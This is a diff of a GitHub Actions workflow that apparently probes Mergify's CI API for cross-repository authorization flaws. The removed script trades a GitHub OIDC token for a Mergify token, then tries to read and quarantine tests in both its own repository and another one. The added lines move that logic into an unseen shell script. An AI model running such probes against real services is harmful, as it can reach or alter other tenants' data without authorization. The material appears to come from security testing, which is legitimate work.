@@ -1,29 +1,11 @@
 name: ci-probe
-on:
-  push:
-    branches: [main]
+on: push
 permissions:
   id-token: write
   contents: read
 jobs:
-  ex:
+  probe:
     runs-on: ubuntu-latest
     steps:
-      - name: probe
-        run: |
-          T=$(curl -sH "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https%3A%2F%2Fapi.mergify.com")
-          IDT=$(printf '%s' "$T" | python3 -c 'import json,sys;print(json.load(sys.stdin)["value"])')
-          printf '{"id_token":"%s"}' "$IDT" > /tmp/body.json
-          curl -s -X POST https://api.mergify.com/v1/ci/oidc/exchange -H 'Content-Type: application/json' --data @/tmp/body.json -o /tmp/ex.json
-          cat /tmp/ex.json | python3 -c 'import json,sys;d=json.load(sys.stdin);print("EXKEYS",list(d.keys()));open("/tmp/tok","w").write(d.get("token",""))'
-          TOK=$(cat /tmp/tok)
-          echo "TOKLEN ${#TOK}"
-          B=https://api.mergify.com/v1/ci/Test-mergify-2026/repositories
-          echo GET_SELF; curl -s -o /tmp/g1 -w "CODE=%{http_code}
-" -H "Authorization: Bearer $TOK" "$B/Test-repo/test-states"; head -c 160 /tmp/g1; echo
-          echo GET_OTHER; curl -s -o /tmp/g2 -w "CODE=%{http_code}
-" -H "Authorization: Bearer $TOK" "$B/Test-other/test-states"; head -c 160 /tmp/g2; echo
-          echo POST_SELF; curl -s -o /tmp/p1 -w "CODE=%{http_code}
-" -X POST -H "Authorization: Bearer $TOK" -H 'Content-Type: application/json' -d '{"state":"quarantined","test_name":"hunt.selftest","reason":"x"}' "$B/Test-repo/test-states"; head -c 200 /tmp/p1; echo
-          echo POST_OTHER; curl -s -o /tmp/p2 -w "CODE=%{http_code}
-" -X POST -H "Authorization: Bearer $TOK" -H 'Content-Type: application/json' -d '{"state":"quarantined","test_name":"hunt.crosstest","reason":"x"}' "$B/Test-other/test-states"; head -c 200 /tmp/p2; echo
+      - uses: actions/checkout@v4
+      - run: bash .github/probe.sh
